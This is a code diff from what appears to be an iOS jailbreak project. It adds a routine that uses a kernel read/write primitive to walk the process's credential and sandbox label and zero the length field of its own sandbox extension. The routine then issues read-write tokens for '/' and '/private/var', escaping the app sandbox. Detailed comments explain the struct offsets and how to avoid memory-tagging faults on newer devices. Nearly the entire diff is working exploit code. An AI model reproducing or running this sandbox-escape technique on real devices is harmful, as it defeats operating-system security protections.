@@ -6,6 +6,11 @@
 //
 
 #import <Foundation/Foundation.h>
+#import <errno.h>
+#import <limits.h>
+#import <stdio.h>
+#import <stdlib.h>
+#import <string.h>
 #import <sys/mount.h>
 #import <sys/stat.h>
 
@@ -15,8 +20,183 @@
 #import "../kexploit/kutils.h"
 #import "../kexploit/vnode.h"
 #import "../kexploit/offsets.h"
+#import "../kexploit/xpaci.h"
+#import "../kexploit/terminus_backend.h"
 #import "../research/sandbox_research.h"
 #import "../kexploit/kexploit_opa334.h"
+
+// Terminus krw_api.m: exact zero store through the sealed zero carrier.
+extern int krw_kzero64(uint64_t kaddr);
+
+// ---------------------------------------------------------------------------
+// mtefix19: safe /private/var read/write unlock for the iOS 27 Terminus target
+// (MIE / 42-bit VA / MTE tags).
+//
+// The original patch_sandbox_ext() body below walks sandbox_label /
+// extension_set with the pre-iOS-27 struct layout and raw kread/kwrite calls.
+// On 24A446 that read a tagged pointer whose tag did not match the allocation
+// and the kernel took an MTE tag fault inside kread64 (mtefix18 panic:
+// far 0xfcfffe349f34baf0 vs allocation tag 0x9). This path is the method
+// proven on iPhone18,2 / 24A446 by FilzaJailed27 and lara
+// (krw_sandbox_issue_tokens):
+//
+//   1. issue + consume an ordinary rw extension for our own tmp directory;
+//   2. locate that extension record through
+//      proc_self -> proc_ro -> ucred -> cr_label -> sandbox -> ext set
+//      (9 class buckets; node {next, ext list, class name};
+//       ext {next, type@0x36, path@0x40, length@0x48});
+//   3. zero ONLY the 8-byte path length with krw_kzero64 (zero-only carrier;
+//      the unsigned-max carrier must not touch this small MTE-tagged object);
+//   4. while length == 0 the kernel issues rw tokens for "/" and "/private/var";
+//   5. release the temporary handle: the kernel unlinks and frees the
+//      wide-open record, so nothing patched outlives the call;
+//   6. consume the issued tokens -> rw below those paths.
+// Every pointer read keeps its MTE tag nibble (xpaci canonicalises the 42-bit
+// VA and re-applies the raw tag) and every range is checked before the read
+// is issued.
+// ---------------------------------------------------------------------------
+
+static const uint64_t kSbxExtSetOffset = 0x10;
+static const unsigned kSbxBucketCount = 9;
+static const uint64_t kSbxClassListOffset = 0x08;
+static const uint64_t kSbxExtTypeOffset = 0x36;
+static const uint64_t kSbxExtPathOffset = 0x40;
+static const uint64_t kSbxExtLengthOffset = 0x48;
+static const unsigned kSbxMaxList = 4096;
+
+static bool sbx_is_kernel_ptr(uint64_t v) {
+    if (!v) return false;
+    uint64_t norm = v | 0x0f00000000000000ULL;
+    return norm >= 0xfffffe0000000000ULL && norm < 0xfffffffffffff000ULL;
+}
+
+static bool sbx_read_ptr(uint64_t addr, uint64_t *out) {
+    if (!out || !sbx_is_kernel_ptr(addr)) return false;
+    uint64_t raw = 0;
+    if (terminus_backend_read(addr, &raw, sizeof raw) != 0) return false;
+    uint64_t v = xpaci(raw);
+    if (!sbx_is_kernel_ptr(v)) return false;
+    *out = v;
+    return true;
+}
+
+// 1 = pointer read, 0 = NULL terminator, -1 = read failed.
+static int sbx_read_link(uint64_t addr, uint64_t *out) {
+    if (!out || !sbx_is_kernel_ptr(addr)) return -1;
+    uint64_t raw = 0;
+    if (terminus_backend_read(addr, &raw, sizeof raw) != 0) return -1;
+    if (raw == 0) { *out = 0; return 0; }
+    uint64_t v = xpaci(raw);
+    if (!sbx_is_kernel_ptr(v)) return -1;
+    *out = v;
+    return 1;
+}
+
+static bool sbx_find_extension(uint64_t set, const char *path, uint64_t *extOut) {
+    const uint64_t wanted = strlen(path);
+    if (wanted == 0 || wanted >= PATH_MAX) return false;
+    for (unsigned bucket = 0; bucket < kSbxBucketCount; ++bucket) {
+        uint64_t node = 0;
+        if (sbx_read_link(set + 8ULL * bucket, &node) < 0) return false;
+        for (unsigned n = 0; node && n < kSbxMaxList; ++n) {
+            uint64_t ext = 0;
+            if (sbx_read_link(node + kSbxClassListOffset, &ext) < 0) return false;
+            for (unsigned e = 0; ext && e < kSbxMaxList; ++e) {
+                uint8_t type = 0xff;
+                uint64_t fields[2] = {0, 0};
+                if (terminus_backend_read(ext + kSbxExtTypeOffset, &type, 1) != 0 ||
+                    terminus_backend_read(ext + kSbxExtPathOffset, fields, sizeof fields) != 0) {
+                    return false;
+                }
+                if (type == 0 && fields[1] == wanted) {
+                    char stored[PATH_MAX];
+                    memset(stored, 0, sizeof stored);
+                    uint64_t pathPtr = xpaci(fields[0]);
+                    if (sbx_is_kernel_ptr(pathPtr) &&
+                        terminus_backend_read(pathPtr, stored, (size_t)wanted) == 0 &&
+                        memcmp(stored, path, (size_t)wanted) == 0) {
+                        *extOut = ext;
+                        return true;
+                    }
+                }
+                if (sbx_read_link(ext, &ext) < 0) return false;
+            }
+            if (sbx_read_link(node, &node) < 0) return false;
+        }
+    }
+    return false;
+}
+
+static int sbx_escape_tokens_var_rw(void) {
+    if (check_sandbox_var_rw() == 0) return 0;
+
+    char resolved[PATH_MAX];
+    NSString *temporary = [NSTemporaryDirectory() stringByStandardizingPath];
+    const char *own = realpath(temporary.fileSystemRepresentation, resolved);
+    if (!own) own = temporary.fileSystemRepresentation;
+    size_t ownLength = strlen(own);
+    char ownPath[PATH_MAX];
+    snprintf(ownPath, sizeof ownPath, "%s", own);
+    while (ownLength > 1 && ownPath[ownLength - 1] == '/') {
+        ownPath[--ownLength] = 0;
+    }
+
+    char *ownToken = sandbox_extension_issue_file("com.apple.app-sandbox.read-write", ownPath, 0);
+    int64_t handle = ownToken ? sandbox_extension_consume(ownToken) : -1;
+    free(ownToken);
+    if (handle < 0) {
+        printf("[SANDBOX] token escape: could not consume own tmp extension (errno=%d)\n", errno);
+        return -1;
+    }
+
+    bool ok = false;
+    uint64_t proc = proc_self();
+    uint64_t ro = 0, backref = 0, cred = 0, label = 0, sandbox = 0, set = 0, ext = 0;
+    if (!sbx_is_kernel_ptr(proc)) {
+        printf("[SANDBOX] token escape: proc_self failed\n");
+    } else if (!sbx_read_ptr(proc + off_proc_p_proc_ro, &ro) ||
+               !sbx_read_ptr(ro, &backref) ||
+               (backref | 0x0f00000000000000ULL) != (proc | 0x0f00000000000000ULL)) {
+        printf("[SANDBOX] token escape: proc_ro walk failed (proc=%#llx ro=%#llx backref=%#llx)\n",
+               proc, ro, backref);
+    } else if (!sbx_read_ptr(ro + off_proc_ro_p_ucred, &cred) ||
+               !sbx_read_ptr(cred + off_ucred_cr_label, &label) ||
+               !sbx_read_ptr(label + off_label_l_perpolicy_sandbox, &sandbox) ||
+               !sbx_read_ptr(sandbox + kSbxExtSetOffset, &set)) {
+        printf("[SANDBOX] token escape: cred/label/sandbox walk failed\n");
+    } else if (!sbx_find_extension(set, ownPath, &ext)) {
+        printf("[SANDBOX] token escape: own tmp extension not found in sandbox set\n");
+    } else {
+        uint64_t lenAddr = ext + kSbxExtLengthOffset;
+        uint64_t check = ~0ULL;
+        if (krw_kzero64(lenAddr) != 0 ||
+            terminus_backend_read(lenAddr, &check, sizeof check) != 0 || check != 0) {
+            printf("[SANDBOX] token escape: length clear failed (readback=%#llx)\n", check);
+        } else {
+            static const char *const paths[] = { "/", "/private/var" };
+            int consumed = 0;
+            for (int i = 0; i < 2; i++) {
+                char *tok = sandbox_extension_issue_file("com.apple.app-sandbox.read-write",
+                                                         paths[i], 0);
+                if (!tok) {
+                    printf("[SANDBOX] token escape: token for %s refused (errno=%d)\n",
+                           paths[i], errno);
+                    continue;
+                }
+                int64_t h = sandbox_extension_consume(tok);
+                free(tok);
+                if (h >= 0) consumed++;
+            }
+            ok = (consumed > 0) && (check_sandbox_var_rw() == 0);
+            printf("[SANDBOX] token escape: issued+consumed=%d rw=%d\n", consumed, ok);
+        }
+    }
+
+    int released = sandbox_extension_release(handle);
+    printf("[SANDBOX] token escape %s (temp handle released=%d)\n",
+           ok ? "ok" : "failed", released == 0);
+    return ok ? 0 : -1;
+}
 
 
 // The original idea is from https://x.com/CrazyMind90/status/2040484080622465056
@@ -24,6 +204,12 @@
 // This is almost same behavior with sandbox_extension_consume with r/w on root
 // Confirmed works on iPhone 14 Pro/17.2.1, iPhone SE3/26.0
 int patch_sandbox_ext(void) {
+    // mtefix19: on iOS 27 Terminus targets (MIE) the pre-27 raw struct walk
+    // below faults on tagged sandbox pointers (mtefix18 panic). Route those
+    // devices to the proven token method instead; older iOS keeps the walk.
+    if (terminus_backend_target_supported()) {
+        return sbx_escape_tokens_var_rw();
+    }
     uint64_t label = proc_get_cred_label(proc_self());
     uint64_t sbx = label_get_sandbox(label);
     struct sandbox_label sbx_lbl = {0};
